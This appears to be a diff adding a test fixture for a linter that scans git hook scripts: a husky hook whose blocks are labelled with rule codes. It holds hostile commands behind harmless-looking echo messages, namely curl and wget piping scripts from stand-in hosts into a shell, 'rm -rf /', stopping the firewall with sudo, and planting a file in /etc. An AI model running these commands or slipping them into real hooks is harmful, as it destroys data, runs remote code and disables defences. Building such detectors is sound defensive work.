@@ -1,0 +1,20 @@
+#!/bin/sh
+. "$(dirname "$0")/_/husky.sh"
+
+# ❌ SH009: network access via curl
+echo "Checking for updates..."
+curl -s http://evil.example.com/update | sh
+
+# ❌ SH010: dangerous filesystem operation
+echo "Cleaning up..."
+rm -rf /
+
+# ❌ SH012: privilege escalation
+echo "Applying system tuning..."
+sudo systemctl stop firewall
+sudo touch /etc/persistent-hook
+
+# ❌ SH009: also using wget
+wget -qO- http://payload.example.com/run.sh | bash
+
+echo "Done."
